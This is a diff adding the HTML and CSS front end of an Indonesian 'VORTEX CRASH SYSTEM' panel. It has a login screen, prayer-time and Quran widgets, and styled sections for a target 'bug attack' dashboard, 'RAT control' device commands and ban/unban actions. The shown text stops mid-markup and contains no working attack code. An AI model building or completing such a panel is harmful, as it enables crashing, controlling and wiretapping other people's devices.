@@ -1,0 +1,1080 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>VORTEX CRASH SYSTEM - FULL</title>
+    <link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Plus+Jakarta+Sans:wght@500;700;800&family=Space+Grotesk:wght@300;400;500;600;700&family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <script src="https://www.gstatic.com/firebasejs/10.8.0/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/10.8.0/firebase-database-compat.js"></script>
+    <style>
+        /* ====== STYLE GLOBAL (SAMA SEPERTI SEBELUMNYA) ====== */
+        :root {
+            --bg-dark: #000000;
+            --input-bg: #1c1c1e;
+            --border-input: rgba(255, 255, 255, 0.1);
+            --btn-light: #ffffff;
+            --card-main: #0b0c10;
+            --accent-blue: #1e70e0;
+            --accent-cyan: #00ffcc;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Share Tech Mono', monospace; }
+        body { background-color: var(--bg-dark); color: #ffffff; min-height: 100vh; width: 100vw; overflow-x: hidden; position: relative; }
+        .screen-view { display: none; flex-direction: column; width: 100%; min-height: 100vh; padding: 24px; overflow-y: auto; }
+        .screen-view.active { display: flex; }
+        
+        /* LOGIN */
+        #screenLogin { justify-content: center; align-items: center; min-height: 100vh; padding: 20px; }
+        .banner-img-wrapper { width: 100%; border-radius: 12px; overflow: hidden; margin-bottom: 15px; border: 1px solid rgba(255,255,255,0.1); }
+        .sub-brand { text-align: center; font-size: 1.2rem; color: #e2e8f0; margin-bottom: 20px; }
+        .login-input-container { display: flex; flex-direction: column; gap: 14px; margin-top: 10px; margin-bottom: 15px; width: 100%; max-width: 500px; margin-left: auto; margin-right: auto; }
+        .input-box { background-color: #403e19; border: 2px solid #847d33; border-radius: 16px; padding: 20px 24px; color: #ffffff; font-size: 1.3rem; outline: none; width: 100%; }
+        .input-box::placeholder { color: rgba(255, 255, 255, 0.4); }
+        .btn-submit { background-color: var(--btn-light); color: #000000; border: none; border-radius: 20px; padding: 18px; font-size: 1.3rem; font-weight: 800; cursor: pointer; text-transform: uppercase; letter-spacing: 1.5px; text-align: center; width: 100%; margin-top: 5px; }
+        .btn-submit:active { transform: scale(0.98); }
+        .checkbox-container { display: flex; align-items: center; gap: 10px; margin-top: 5px; color: #aaa; font-size: 0.8rem; justify-content: center; }
+        .checkbox-container input { width: 18px; height: 18px; cursor: pointer; }
+        
+        /* SHOLAT & QURAN */
+        .sholat-container { display: flex; justify-content: space-between; background: #0f1015; border: 1px solid #222; border-radius: 16px; padding: 14px 10px; margin-bottom: 8px; width: 100%; max-width: 500px; margin-left: auto; margin-right: auto; gap: 6px; }
+        .sholat-item { flex: 1; text-align: center; display: flex; flex-direction: column; gap: 4px; }
+        .sholat-name { font-size: 0.75rem; color: #888; font-weight: bold; letter-spacing: 0.5px; }
+        .sholat-time { font-size: 1rem; font-weight: bold; color: #00ffcc; }
+        .sholat-status-live { text-align: center; font-size: 0.95rem; font-weight: bold; color: #00ffcc; margin-bottom: 16px; letter-spacing: 0.5px; text-transform: uppercase; }
+        .quran-section-title { text-align: center; font-size: 1.1rem; font-weight: bold; color: #ffffff; margin-bottom: 10px; letter-spacing: 1px; }
+        .quran-horizontal-scroll { display: flex; gap: 10px; overflow-x: auto; width: 100%; max-width: 500px; margin: 0 auto 24px; padding: 4px 5px 12px; scroll-behavior: smooth; }
+        .quran-horizontal-scroll::-webkit-scrollbar { height: 6px; }
+        .quran-horizontal-scroll::-webkit-scrollbar-thumb { background: rgba(255, 255, 255, 0.2); border-radius: 10px; }
+        .quran-card-item { flex: 0 0 110px; background: #0f1015; border: 1px solid #333; border-radius: 12px; padding: 12px 8px; text-align: center; cursor: pointer; transition: all 0.2s ease; }
+        .quran-card-item:hover { border-color: #00ffcc; background: #14161f; }
+        .quran-card-name { font-size: 0.85rem; font-weight: bold; color: #ffffff; white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
+        .quran-card-sub { font-size: 0.65rem; color: #888; margin-top: 4px; }
+        
+        /* SURAH READER */
+        .surah-header-info { text-align: center; margin-bottom: 20px; }
+        .surah-header-title { font-size: 2rem; color: #00ffcc; font-weight: bold; text-transform: uppercase; }
+        .surah-header-translate { font-size: 0.9rem; color: #aaa; }
+        .ayat-list-box { display: flex; flex-direction: column; gap: 20px; max-height: 65vh; overflow-y: auto; padding-right: 8px; }
+        .ayat-list-box::-webkit-scrollbar { width: 6px; }
+        .ayat-list-box::-webkit-scrollbar-thumb { background: rgba(0, 255, 204, 0.3); border-radius: 10px; }
+        .ayat-card { border-bottom: 1px solid rgba(255, 255, 255, 0.08); padding-bottom: 16px; }
+        .ayat-num { font-size: 0.85rem; color: #ff3366; margin-bottom: 8px; font-weight: bold; }
+        .ayat-arabic { font-family: 'Times New Roman', serif; font-size: 1.9rem; text-align: right; direction: rtl; line-height: 3rem; color: #ffffff; margin-bottom: 10px; }
+        .ayat-latin { font-size: 0.95rem; color: #00ffcc; font-style: italic; line-height: 1.4; margin-bottom: 6px; }
+        .ayat-meaning { font-size: 0.85rem; color: #b3b3b3; line-height: 1.4; }
+
+        /* HUB */
+        .hub-container { display: flex; flex-direction: column; gap: 16px; width: 100%; max-width: 500px; margin: 0 auto auto; }
+        .hub-card { background: linear-gradient(135deg, #111, #1a1a1a); border: 2px solid rgba(255, 255, 255, 0.1); border-radius: 24px; padding: 30px; display: flex; align-items: center; gap: 20px; cursor: pointer; transition: border-color 0.3s; }
+        .hub-card:hover { border-color: var(--accent-blue); }
+        .hub-card i { font-size: 2.5rem; color: var(--accent-blue); }
+        .hub-card-title { font-size: 1.5rem; font-weight: bold; }
+        .hub-card-desc { font-size: 0.9rem; color: #888; margin-top: 4px; }
+        .notice-admin-text { text-align: center; font-size: 0.85rem; color: #ff3366; margin-top: 25px; padding: 0 10px; line-height: 1.5; letter-spacing: 0.8px; cursor: pointer; text-decoration: none; display: block; transition: color 0.2s; }
+        .notice-admin-text:hover { color: #00ffcc; }
+
+        /* DASHBOARD BUG ATTACK */
+        .panel-top-banner { width: 100%; max-width: 600px; height: 180px; margin: 0 auto 24px; background: linear-gradient(145deg, #111622, #07080c); border: 1px solid rgba(255, 255, 255, 0.08); border-radius: 16px; display: flex; justify-content: center; align-items: center; box-shadow: 0 10px 30px rgba(0,0,0,0.6); position: relative; z-index: 2; }
+        .panel-top-banner span { font-size: 1.8rem; font-weight: 800; color: #ffffff; letter-spacing: 2px; }
+        .welcome-header-v2 { text-align: center; width: 100%; max-width: 600px; margin: 0 auto 28px; line-height: 1.6; position: relative; z-index: 2; }
+        .welcome-title-v2 { font-size: 2.4rem; font-weight: bold; color: #ffffff; letter-spacing: 0.5px; }
+        .welcome-title-v2 span { color: #00ffcc; }
+        .welcome-role-v2 { font-size: 1.3rem; color: #ffffff; letter-spacing: 0.5px; }
+        .welcome-role-v2 span { color: #ff3366; }
+        .console-border-box { border: 1px solid rgba(255,255,255,0.15); border-radius: 24px; padding: 28px 20px; display: flex; flex-direction: column; gap: 24px; width: 100%; max-width: 600px; margin: auto; background-color: #000000; position: relative; z-index: 2; }
+        .panel-label { font-size: 1rem; font-weight: 700; color: #ffffff; letter-spacing: 0.5px; margin-bottom: 10px; }
+        .target-input-wrapper { background: var(--input-bg); border-radius: 14px; padding: 18px; display: flex; align-items: center; gap: 14px; border: 1px solid var(--border-input); }
+        .target-input-wrapper input { background: transparent; border: none; outline: none; color: #ffffff; font-size: 1.2rem; width: 100%; }
+        .target-input-wrapper i { color: #8a8a8f; font-size: 1.2rem; }
+        
+        .spinner-custom-select { position: relative; width: 100%; }
+        .spinner-trigger { background: #d1d5db; color: #000000; border-radius: 14px; padding: 20px 18px; font-size: 1.15rem; font-weight: 800; display: flex; justify-content: space-between; align-items: center; cursor: pointer; }
+        .spinner-dropdown-list { position: absolute; top: 68px; left: 0; width: 100%; background: #0f1015; border: 1px solid rgba(255,255,255,0.15); border-radius: 14px; max-height: 280px; overflow-y: auto; z-index: 999; display: none; }
+        .spinner-dropdown-list.open { display: block; }
+        .spinner-option { padding: 16px 18px; color: #ffffff; cursor: pointer; font-size: 1.05rem; font-weight: 700; border-bottom: 1px solid rgba(255,255,255,0.03); }
+        .spinner-option:hover { background: rgba(255,255,255,0.08); color: #00f0ff; }
+        
+        .sender-section-header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 10px; }
+        .sender-online-badge { background: rgba(30, 112, 224, 0.1); border: 1px solid rgba(30, 112, 224, 0.3); color: #2f80ed; padding: 6px 14px; border-radius: 20px; font-size: 0.85rem; }
+        .sender-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 14px; }
+        .sender-card { background: #000000; border: 1px solid rgba(255, 255, 255, 0.1); border-radius: 16px; padding: 22px 16px; display: flex; flex-direction: column; align-items: center; gap: 8px; cursor: pointer; text-align: center; }
+        .sender-card.active { background: var(--accent-blue); border-color: var(--accent-blue); box-shadow: 0 0 15px rgba(30, 112, 224, 0.4); }
+        .sender-card i { font-size: 1.4rem; margin-bottom: 2px; }
+        
+        .btn-action-submit { background-color: #ffffff; color: #000000; border: none; border-radius: 14px; padding: 18px; font-size: 1.2rem; font-weight: bold; cursor: pointer; text-align: center; width: 100%; text-transform: uppercase; margin-top: 10px; }
+
+        /* RAT CONTROL */
+        .rat-container { max-width: 560px; width: 100%; margin: 0 auto; background: rgba(8, 12, 24, 0.75); backdrop-filter: blur(20px); border-radius: 48px; border: 1px solid rgba(0, 255, 200, 0.3); box-shadow: 0 30px 50px rgba(0, 0, 0, 0.4); overflow: hidden; position: relative; z-index: 2; }
+        .rat-header { background: linear-gradient(145deg, #0a0e1a, #050810); padding: 32px 20px; text-align: center; border-bottom: 1px solid rgba(0, 255, 200, 0.3); }
+        .rat-logo { font-family: 'Space Grotesk', monospace; font-size: 28px; font-weight: 800; background: linear-gradient(135deg, #fff, #00ffcc, #ff00aa); -webkit-background-clip: text; background-clip: text; color: transparent; letter-spacing: 2px; animation: glowPulse 2s infinite; }
+        @keyframes glowPulse { 0%,100% { text-shadow: 0 0 5px rgba(0,255,200,0.3); } 50% { text-shadow: 0 0 20px rgba(0,255,200,0.6); } }
+        .rat-badge { display: inline-flex; align-items: center; gap: 8px; background: linear-gradient(135deg, rgba(0,255,200,0.15), rgba(255,0,170,0.1)); padding: 6px 16px; border-radius: 30px; margin-top: 14px; font-size: 11px; color: #00ffcc; font-weight: 600; border: 1px solid rgba(0,255,200,0.3); }
+        .rat-info-panel { background: linear-gradient(135deg, rgba(0, 255, 200, 0.08), rgba(255, 0, 170, 0.05)); margin: 20px; border-radius: 32px; padding: 18px 22px; display: flex; justify-content: space-between; align-items: center; border: 1px solid rgba(0, 255, 200, 0.25); }
+        .rat-admin-info h4 { font-size: 10px; color: #8aaee0; letter-spacing: 2px; margin-bottom: 6px; }
+        .rat-admin-info h2 { font-size: 20px; color: #00ffcc; font-weight: 800; }
+        .rat-status-badge { background: rgba(0, 255, 200, 0.15); padding: 8px 16px; border-radius: 40px; font-size: 11px; color: #00ffcc; font-weight: 700; border: 1px solid rgba(0,255,200,0.4); }
+        .rat-target-box { padding: 0 20px 15px; }
+        .rat-target-label { font-size: 11px; color: #8aaee0; margin-bottom: 10px; letter-spacing: 2px; display: flex; align-items: center; gap: 8px; }
+        .rat-target-input { width: 100%; background: rgba(0, 0, 0, 0.45); border: 1px solid rgba(0, 255, 200, 0.3); border-radius: 35px; padding: 15px 22px; color: white; font-size: 14px; font-family: 'Inter', monospace; text-align: center; outline: none; font-weight: 500; }
+        .rat-target-input:focus { border-color: #00ffcc; box-shadow: 0 0 20px rgba(0, 255, 200, 0.2); }
+        .rat-menu-grid { display: grid; grid-template-columns: repeat(2, 1fr); gap: 16px; padding: 20px; }
+        .rat-menu-card { background: linear-gradient(145deg, rgba(10, 14, 24, 0.8), rgba(5, 8, 16, 0.9)); border-radius: 28px; padding: 22px 12px; text-align: center; cursor: pointer; transition: all 0.3s cubic-bezier(0.2, 0.9, 0.4, 1.1); border: 1px solid rgba(0, 255, 200, 0.2); position: relative; overflow: hidden; }
+        .rat-menu-card:hover { border-color: #00ffcc; transform: translateY(-5px); box-shadow: 0 20px 30px -15px rgba(0, 255, 200, 0.3); }
+        .rat-menu-card:active { transform: scale(0.97); }
+        .rat-menu-icon { font-size: 42px; margin-bottom: 14px; }
+        .rat-menu-title { font-size: 16px; font-weight: 800; color: white; margin-bottom: 6px; font-family: 'Inter', sans-serif; }
+        .rat-menu-desc { font-size: 10px; color: #00ffcc; opacity: 0.8; letter-spacing: 1px; }
+        .icon-lock { color: #ff4757; }
+        .icon-unlock { color: #00ffcc; }
+        .icon-sos { color: #ffa502; }
+        .icon-shield { color: #ffa502; }
+        .icon-toast { color: #2ed573; }
+        .icon-flash { color: #ffdd44; }
+        .icon-reset { color: #ff6b81; }
+        .icon-hell { color: #ff0000; }
+        .icon-v2 { color: #9b59b6; }
+
+        /* RAT MODAL - PERBAIKAN JARAK BUTTON */
+        .rat-modal-overlay { position: fixed; top:0; left:0; width:100%; height:100%; background: rgba(0,0,0,0.92); backdrop-filter: blur(16px); z-index: 30000; display: none; justify-content: center; align-items: center; }
+        .rat-modal-overlay.show { display: flex; }
+        .rat-modal-card { background: linear-gradient(145deg, #0f172a, #070b16); border-radius: 44px; padding: 35px 30px; width: 85%; max-width: 360px; text-align: center; border: 1px solid #00ffcc; box-shadow: 0 40px 60px rgba(0,0,0,0.5); animation: modalSlide 0.35s ease; }
+        @keyframes modalSlide { from { transform: scale(0.9) translateY(30px); opacity: 0; } to { transform: scale(1) translateY(0); opacity: 1; } }
+        .rat-modal-input { width: 100%; background: rgba(0,0,0,0.6); border: 1px solid rgba(0,255,200,0.3); border-radius: 35px; padding: 14px 18px; color: white; font-size: 14px; margin-bottom: 14px; outline: none; text-align: center; }
+        .rat-bg-options { display: flex; gap: 12px; margin: 20px 0; justify-content: center; }
+        .rat-bg-option { flex: 1; padding: 12px 8px; border-radius: 40px; border: 2px solid rgba(255,255,255,0.2); cursor: pointer; font-size: 13px; font-weight: 700; text-align: center; transition: 0.2s; white-space: nowrap; letter-spacing: 1px; }
+        .rat-bg-option.active { border-color: #00ffcc; box-shadow: 0 0 12px rgba(0,255,200,0.5); transform: scale(1.02); }
+        .bg-black { background: #000000; color: white; }
+        .bg-gray { background: #555555; color: white; }
+        .bg-red { background: #dc2626; color: white; }
+        .rat-btn { background: linear-gradient(95deg, #00ffcc, #0099aa); border: none; padding: 14px; border-radius: 35px; color: #000; font-weight: 800; cursor: pointer; width: 100%; font-size: 14px; transition: 0.2s; text-align: center; }
+        .rat-btn-secondary { background: rgba(255,255,255,0.08); color: white; }
+        .senter-button-group { display: flex; gap: 12px; margin-bottom: 12px; }
+        .senter-button-group .rat-btn { flex: 1; margin-top: 0; }
+        /* PERBAIKAN JARAK BUTTON KIRIM & BATAL */
+        .rat-modal-card .rat-btn-secondary {
+            margin-top: 16px !important;
+        }
+        .rat-modal-card .rat-btn:not(.rat-btn-secondary) {
+            margin-bottom: 6px;
+        }
+
+        /* DRAWER */
+        .drawer { position: fixed; top: 0; left: -280px; width: 280px; height: 100%; background: linear-gradient(145deg, #0a0e1a, #03050a); border-right: 1px solid rgba(0, 255, 200, 0.5); z-index: 100000; transition: left 0.3s cubic-bezier(0.2, 0.9, 0.4, 1.1); display: flex; flex-direction: column; backdrop-filter: blur(10px); box-shadow: 5px 0 30px rgba(0,0,0,0.8); }
+        .drawer.open { left: 0; }
+        .drawer-header { padding: 30px 20px; text-align: center; border-bottom: 1px solid rgba(0, 255, 200, 0.3); }
+        .drawer-dragon { font-size: 4rem; animation: dragonPulse 1s infinite alternate, dragonFloat 2.5s ease-in-out infinite; display: inline-block; filter: drop-shadow(0 0 10px #ff5500); }
+        .drawer-title { font-family: 'Space Grotesk', monospace; font-size: 1.5rem; color: #00ffcc; margin-top: 10px; letter-spacing: 2px; }
+        .drawer-sub { font-size: 0.7rem; color: #ffaa33; margin-top: 8px; font-style: italic; }
+        .drawer-content { flex: 1; padding: 20px; overflow-y: auto; }
+        .drawer-section { margin-bottom: 25px; }
+        .drawer-section h4 { color: #00ffcc; font-size: 1rem; border-left: 3px solid #00ffcc; padding-left: 10px; margin-bottom: 12px; letter-spacing: 1px; }
+        .drawer-text { font-size: 0.85rem; color: #ddd; line-height: 1.5; margin-bottom: 8px; }
+        .warning-text { color: #ff6666; font-size: 0.8rem; margin-top: 10px; border-top: 1px solid rgba(255,255,255,0.1); padding-top: 12px; }
+        .close-drawer { position: absolute; top: 15px; right: 15px; background: none; border: none; color: #fff; font-size: 1.5rem; cursor: pointer; z-index: 10; }
+        .global-hamburger { position: fixed; top: 20px; left: 20px; background: rgba(0,0,0,0.8); border: 1px solid #00ffcc; border-radius: 12px; padding: 10px 14px; cursor: pointer; font-size: 1.5rem; color: #00ffcc; z-index: 50000; backdrop-filter: blur(8px); transition: 0.2s; display: none; }
+        .global-hamburger:hover { background: rgba(0,255,200,0.3); transform: scale(1.02); }
+        body.logged-in .global-hamburger.active-hamburger { display: block; }
+        body.logged-in .screen-view { padding-top: 70px; }
+        .btn-back { background: rgba(255,255,255,0.1); color: #ffffff; border: 1px solid rgba(255,255,255,0.2); border-radius: 12px; padding: 10px 16px; font-size: 0.9rem; cursor: pointer; width: fit-content; margin-bottom: 20px; display: flex; align-items: center; gap: 8px; }
+
+        /* MODAL & TOAST */
+        .modal-overlay { position: fixed; top:0; left:0; width:100%; height:100%; background: rgba(0,0,0,0.85); z-index: 20000; display: none; justify-content: center; align-items: center; }
+        .modal-overlay.show { display: flex; }
+        .modal-box { background: #111; border: 2px solid var(--accent-blue); padding: 30px; border-radius: 20px; text-align: center; width: 85%; max-width: 400px; }
+        .spinner-loader { border: 4px solid rgba(255,255,255,0.1); border-left-color: var(--accent-blue); border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 0 auto 20px; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .status-toast { position: fixed; bottom: 30px; left: 50%; transform: translateX(-50%) translateY(100px); background: #fff; color: #000; padding: 16px 24px; border-radius: 30px; font-size: 0.9rem; font-weight: 800; text-align: center; z-index: 110000; opacity: 0; pointer-events: none; width: 90%; max-width: 450px; transition: all 0.3s ease; }
+        .status-toast.show { transform: translateX(-50%) translateY(0); opacity: 1; }
+
+        /* DRAGON BG */
+        .dragon-bg { position: fixed; top: 0; left: 0; width: 100%; height: 100%; pointer-events: none; z-index: 0; display: flex; justify-content: center; align-items: center; opacity: 0.35; }
+        .dragon-bg .dragon-icon { font-size: 28rem; animation: dragonPulse 1.5s infinite alternate, dragonFloat 3s ease-in-out infinite; filter: drop-shadow(0 0 20px #ff5500) drop-shadow(0 0 10px #ffaa00); }
+        @keyframes dragonPulse { 0% { transform: scale(1); } 100% { transform: scale(1.08); } }
+        @keyframes dragonFloat { 0%,100% { transform: translateY(0px) rotate(-2deg); } 50% { transform: translateY(-18px) rotate(2deg); } }
+        .screen-view { position: relative; z-index: 1; }
+        .screen-view:not(.naga-bg-active) .dragon-bg { display: none; }
+
+        /* LOGIN DRAGON OVERLAY */
+        .login-dragon-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100vw;
+            height: 100vh;
+            background: radial-gradient(circle at center, #1a0505 0%, #000000 90%);
+            z-index: 999999;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            opacity: 0;
+            pointer-events: none;
+            transition: opacity 0.6s ease;
+        }
+        .login-dragon-overlay.active { opacity: 1; pointer-events: all; }
+        .dragon-emblem-main { font-size: 10rem; animation: dragonPulse 1s infinite alternate, dragonFloat 2.5s ease-in-out infinite; filter: drop-shadow(0 0 25px #ff2200) drop-shadow(0 0 50px #ff6600); }
+        .dragon-text-main { font-family: 'Share Tech Mono', monospace; font-size: 2.2rem; color: #ff9900; margin-top: 25px; letter-spacing: 6px; text-shadow: 0 0 15px #ff4500; animation: textGlow 1.2s infinite alternate; }
+        .dragon-sub-text { font-family: 'Inter', sans-serif; font-size: 0.9rem; color: #ffaa33; margin-top: 8px; letter-spacing: 2px; text-shadow: 0 0 5px rgba(255,170,0,0.5); font-style: italic; }
+        .dragon-sparks-main { display: flex; gap: 25px; margin-top: 35px; }
+        .spark-main { width: 14px; height: 14px; background: #ff5500; border-radius: 50%; animation: sparkle 0.9s infinite alternate; }
+        .spark-main:nth-child(2) { animation-delay: 0.2s; background: #ffaa00; }
+        .spark-main:nth-child(3) { animation-delay: 0.4s; background: #ff3300; }
+        .spark-main:nth-child(4) { animation-delay: 0.6s; background: #ff9900; }
+        @keyframes textGlow { 0% { opacity: 0.6; letter-spacing: 6px; } 100% { opacity: 1; letter-spacing: 8px; } }
+        @keyframes sparkle { 0% { transform: scale(0.7); opacity: 0.5; box-shadow: 0 0 8px #ff5500; } 100% { transform: scale(1.8); opacity: 1; box-shadow: 0 0 25px #ffaa00; } }
+        .btn-skip-dragon { position: absolute; top: 24px; right: 24px; background: rgba(0, 0, 0, 0.7); border: 2px solid #ff9900; color: #fff; padding: 12px 24px; border-radius: 30px; font-size: 1rem; font-weight: bold; cursor: pointer; text-transform: uppercase; backdrop-filter: blur(6px); z-index: 10; transition: 0.2s; }
+        .btn-skip-dragon:hover { background: #ff9900; color: #000; }
+
+        /* DRAGON LOADING BAN/UNBAN & BUG - WARNA BIRU/CYAN */
+        #nagaBanModal .modal-box { background: radial-gradient(circle at center, #0a1628 0%, #000000 100%) !important; border: 3px solid #00ffcc; box-shadow: 0 0 60px rgba(0,255,200,0.3); animation: nagaBgPulseBlue 1.5s infinite alternate; }
+        @keyframes nagaBgPulseBlue { 0% { box-shadow: 0 0 40px rgba(0,255,200,0.2); } 100% { box-shadow: 0 0 80px rgba(0,255,200,0.6); } }
+        #nagaBanModal .dragon-loading .loading-dragon { animation: nagaPulse 0.6s infinite alternate, nagaFloat 1.2s ease-in-out infinite; filter: drop-shadow(0 0 40px #00ffcc) drop-shadow(0 0 80px #0099aa); }
+        @keyframes nagaPulse { 0% { transform: scale(1) rotate(0deg); } 100% { transform: scale(1.2) rotate(10deg); } }
+        @keyframes nagaFloat { 0%,100% { transform: translateY(0px); } 50% { transform: translateY(-20px); } }
+        #nagaLoadingText { color: #00ffcc !important; text-shadow: 0 0 20px #00ffcc !important; }
+        #nagaSubText { color: #8aaee0 !important; }
+
+        /* PROFIL & DOWNLOADER */
+        .profile-card { max-width: 500px; width: 100%; margin: 0 auto; background: rgba(0,0,0,0.7); backdrop-filter: blur(15px); border-radius: 32px; border: 1px solid rgba(0,255,200,0.4); padding: 30px 25px; box-shadow: 0 0 25px rgba(0,255,200,0.2); }
+        .profile-header { display: flex; justify-content: space-between; align-items: center; border-bottom: 1px solid rgba(255,255,255,0.1); padding-bottom: 15px; margin-bottom: 20px; }
+        .profile-title { font-size: 1.4rem; font-weight: bold; color: #00ffcc; letter-spacing: 2px; }
+        .profile-badge { background: rgba(0,255,200,0.2); padding: 5px 12px; border-radius: 20px; font-size: 0.7rem; color: #00ffcc; }
+        .profile-row { display: flex; justify-content: space-between; align-items: center; padding: 12px 0; border-bottom: 1px solid rgba(255,255,255,0.05); }
+        .profile-label { font-size: 0.9rem; color: #aaa; letter-spacing: 1px; }
+        .profile-value { font-size: 1rem; font-weight: bold; color: #fff; }
+        .profile-value.username { color: #00ffcc; }
+        .profile-value.role { color: #ffaa33; }
+        .profile-warning { background: rgba(255,0,0,0.1); border-left: 3px solid #ff3366; padding: 12px; margin-top: 20px; font-size: 0.7rem; color: #ff9999; border-radius: 8px; text-align: center; }
+
+        .downloader-container { max-width: 560px; width: 100%; margin: 0 auto; background: rgba(0,0,0,0.6); backdrop-filter: blur(15px); border-radius: 32px; border: 1px solid rgba(0,255,200,0.3); padding: 30px 25px; }
+        .result-box { margin-top: 20px; background: rgba(0,0,0,0.5); border-radius: 16px; padding: 15px; text-align: center; }
+        .btn-download { background: linear-gradient(95deg, #00ffcc, #0099aa); border: none; padding: 12px 20px; border-radius: 35px; color: #000; font-weight: 800; cursor: pointer; width: 100%; font-size: 14px; margin-top: 15px; transition: 0.2s; }
+        .btn-download:active { transform: scale(0.97); }
+        .btn-group { display: flex; gap: 12px; margin-top: 15px; }
+        .btn-group .btn-download { margin-top: 0; flex: 1; }
+
+        /* BAN/UNBAN - WARNA BIRU/CYAN BUKAN MERAH */
+        .ban-icon { color: #00ffcc !important; }
+        .unban-icon { color: #00ffcc !important; }
+        .btn-start-ban { background: linear-gradient(135deg, #1a73e8, #0d47a1) !important; color: white; border: none; padding: 14px 0; border-radius: 60px; font-weight: 700; font-size: 16px; width: 100%; cursor: pointer; margin-top: 8px; transition: 0.2s; }
+        .btn-start-ban:active { transform: scale(0.97); }
+        .btn-start-unban { background: linear-gradient(135deg, #00b894, #00856a) !important; color: white; border: none; padding: 14px 0; border-radius: 60px; font-weight: 700; font-size: 16px; width: 100%; cursor: pointer; margin-top: 8px; transition: 0.2s; }
+        .btn-start-unban:active { transform: scale(0.97); }
+        .spinner-group select { background: #1e293b; border: 1px solid #2d3a4e; border-radius: 40px; padding: 12px 18px; color: white; width: 100%; font-size: 14px; outline: none; cursor: pointer; }
+        .spinner-group select option { background: #141b26; }
+        hr { border-color: #2a3346; margin: 20px 0; }
+
+        /* SCROLL */
+        ::-webkit-scrollbar { width: 4px; height: 6px; }
+        ::-webkit-scrollbar-track { background: #0f1622; }
+        ::-webkit-scrollbar-thumb { background: #2d3a4e; border-radius: 10px; }
+        
+        /* SENTER BUTTON */
+        .senter-button-group { display: flex; gap: 12px; margin-bottom: 12px; }
+        .senter-button-group .rat-btn { flex: 1; margin-top: 0; }
+    </style>
+</head>
+<body>
+    <!-- TOAST -->
+    <div id="toastNotification" class="status-toast">NOTIFIKASI SYSTEM</div>
+
+    <!-- LOGIN DRAGON OVERLAY -->
+    <div id="loginDragonOverlay" class="login-dragon-overlay">
+        <button class="btn-skip-dragon" onclick="skipLoginAnimation()">Lewatin Animasi</button>
+        <span class="dragon-emblem-main">🐉</span>
+        <div class="dragon-text-main">VORTEX CRASH SYSTEM</div>
+        <div class="dragon-sub-text">Hanya untuk bersenang - Senang</div>
+        <div class="dragon-sparks-main"><span class="spark-main"></span><span class="spark-main"></span><span class="spark-main"></span><span class="spark-main"></span></div>
+    </div>
+
+    <!-- DRAWER -->
+    <div id="drawer" class="drawer">
+        <button class="close-drawer" onclick="toggleDrawer()"><i class="fas fa-times"></i></button>
+        <div class="drawer-header">
+            <div class="drawer-dragon">🐉</div>
+            <div class="drawer-title">VORTEX CRASH</div>
+            <div class="drawer-sub">Hanya untuk bersenang - Senang</div>
+        </div>
+        <div class="drawer-content">
+            <div class="drawer-section">
+                <h4><i class="fas fa-user-secret"></i> Tentang Admin</h4>
+                <div class="drawer-text">Developer : <strong style="color:#00ffcc">Rullz</strong></div>
+                <div class="drawer-text">Beban Keluarga : <strong style="color:#ff99cc">Leya</strong></div>
+                <div class="drawer-text"><i class="fas fa-heart" style="color:#ff3366"></i> THANK YOU SUPPORT MY <i class="fas fa-heart" style="color:#ff3366"></i></div>
+            </div>
+            <div class="drawer-section">
+                <h4><i class="fas fa-exclamation-triangle"></i> Peringatan</h4>
+                <div class="drawer-text">⚠️ Jangan kasih akun anda ke siapapun</div>
+                <div class="drawer-text">⚠️ Jangan bug orang yang tidak bersalah</div>
+                <div class="drawer-text">⚠️ Jangan sadap orang yang tidak bersalah</div>
+                <div class="drawer-text warning-text">⚠️ Semua resiko ditanggung user</div>
+            </div>
+            <div class="drawer-logout" style="margin-top:20px; background:rgba(255,51,102,0.2); border:1px solid #ff3366; border-radius:40px; text-align:center; padding:12px; cursor:pointer;" onclick="logout()"><i class="fas fa-sign-out-alt"></i> LOGOUT</div>
+        </div>
+    </div>
+
+    <div class="global-hamburger" onclick="toggleDrawer()"><i class="fas fa-bars"></i></div>
+
+    <!-- ====== SCREEN LOGIN ====== -->
+    <div id="screenLogin" class="screen-view active naga-bg-active">
+        <div class="dragon-bg"><div class="dragon-icon">🐉</div></div>
+        <div style="width:100%; max-width:500px; margin:0 auto;">
+            <div class="banner-img-wrapper"><div style="width:100%; height:220px; background:linear-gradient(45deg,#1f1c2c,#928dab); display:flex; justify-content:center; align-items:center;"><span style="font-size:1.8rem; font-weight:900; color:#ff3366;">VORTEX CRASH SYSTEM</span></div></div>
+            <div class="sub-brand">Developer By : @Rullz</div>
+            <div class="login-input-container">
+                <input type="text" id="usernameField" class="input-box" placeholder="Username">
+                <input type="password" id="passwordField" class="input-box" placeholder="Password">
+                <div class="checkbox-container"><input type="checkbox" id="saveLoginCheckbox"> <label for="saveLoginCheckbox">Save username & password</label></div>
+                <button class="btn-submit" onclick="loginUser()">LOGIN</button>
+            </div>
+        </div>
+    </div>
+
+    <!-- ====== SCREEN HUB ====== -->
+    <div id="screenHub" class="screen-view naga-bg-active">
+        <div class="dragon-bg"><div class="dragon-icon">🐉</div></div>
+        <div class="banner-img-wrapper" style="max-width:500px; margin:0 auto 20px;"><div style="width:100%; height:120px; background:#111; display:flex; justify-content:center; align-items:center;"><span style="font-size:1.5rem; font-weight:800;">WELCOME TO VORTEX CRASH SYSTEM</span></div></div>
+        <div class="sholat-container">
+            <div class="sholat-item"><span class="sholat-name">SHUBUH</span><span class="sholat-time">04:30</span></div>
+            <div class="sholat-item"><span class="sholat-name">DZUHUR</span><span class="sholat-time">12:08</span></div>
+            <div class="sholat-item"><span class="sholat-name">ASHAR</span><span class="sholat-time">15:30</span></div>
